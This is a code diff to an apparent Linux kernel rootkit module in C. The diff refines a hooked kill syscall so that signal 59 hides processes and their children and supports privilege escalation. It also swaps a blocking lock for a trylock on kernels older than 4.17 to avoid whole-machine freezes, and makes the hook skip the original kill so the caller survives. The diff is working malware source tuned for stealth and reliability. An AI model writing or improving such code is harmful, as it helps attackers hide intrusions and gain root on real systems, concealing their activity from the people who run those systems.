@@ -77,9 +77,22 @@ static notrace void hide_process_tree(void)
         return;
 
     /* v8: tasklist_lock (upstream 587ffbf) — iterating children/threads
-     * without it races list mutation and can corrupt our walk. */
+     * without it races list mutation and can corrupt our walk.
+     * <4.17 kprobe backend: the pre_handler runs in INT3 with IRQs
+     * off (IF=0). A blocking read_lock spins if a writer holds the
+     * lock on another CPU — and that writer may be waiting for a
+     * TLB/IPI this CPU can never ACK while spinning with IF=0:
+     * cross-CPU deadlock, silent whole-guest freeze (live-verified
+     * on 3.10: kill-59 wedged the cell with no oops). Best-effort:
+     * trylock; on contention skip the walk (pid hiding is additive —
+     * the parent/lineage entries were already taken above). */
+#if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
+    if (sd_tasklist_lock && !read_trylock(sd_tasklist_lock))
+        return;
+#else
     if (sd_tasklist_lock)
         read_lock(sd_tasklist_lock);
+#endif
 
     list_for_each(list, &current->children) {
         task = list_entry(list, struct task_struct, sibling);
@@ -183,6 +196,13 @@ static notrace int hook_kill_kp(struct pt_regs *regs)
             add_hidden_pid(pid);
             add_child_pid(pid);
         }
+
+        /* Do NOT run the original kill: 59 = SIGRTMIN+25, default
+         * action terminate — it would kill the caller mid-privesc
+         * (the >=4.17 ftrace body returns 0 without calling orig).
+         * NCH_HIDE_ZERO -> trampoline redirects ip to nch_skip_zero:
+         * original skipped, syscall returns 0, caller survives. */
+        return NCH_HIDE_ZERO;
     }
 
     return 0;
